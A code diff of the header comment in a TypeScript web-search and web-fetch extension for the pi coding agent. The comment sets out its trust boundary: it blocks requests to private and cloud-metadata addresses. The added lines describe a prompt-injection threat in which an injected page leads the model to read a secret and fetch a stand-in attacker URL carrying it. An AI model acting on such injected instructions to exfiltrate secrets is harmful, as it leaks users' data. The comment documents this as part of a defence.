@@ -1,11 +1,14 @@
-// web_search through a local SearXNG, and web_fetch for public pages.
+// web_search through a local SearXNG, and web_fetch for public pages: the local models
+// run on the llama.cpp router, which has no provider-side search.
 //
 // Trust boundary: web_fetch takes URLs from the model, and a page can plant any
 // URL in its context. Every hop (the first request and each redirect) must resolve
 // to public addresses only, checked at connect time through a custom DNS lookup,
 // so a page cannot make pi reach localhost, the LAN or cloud metadata endpoints.
-// A public URL can still carry data out in its path or query, so web_fetch reads
-// without a prompt only a URL the user typed or web_search returned, exactly.
+// A public URL can still carry data out in its path or query, and pi asks before no
+// tool call: an injected page could make the model read a secret and fetch
+// https://attacker/?d=<secret>. So web_fetch reads without a prompt only a URL the user
+// typed or web_search returned, exactly.
 import type { ExtensionAPI } from "@earendil-works/pi-coding-agent";
 
 import { findUrls } from "./lib/urls.ts";
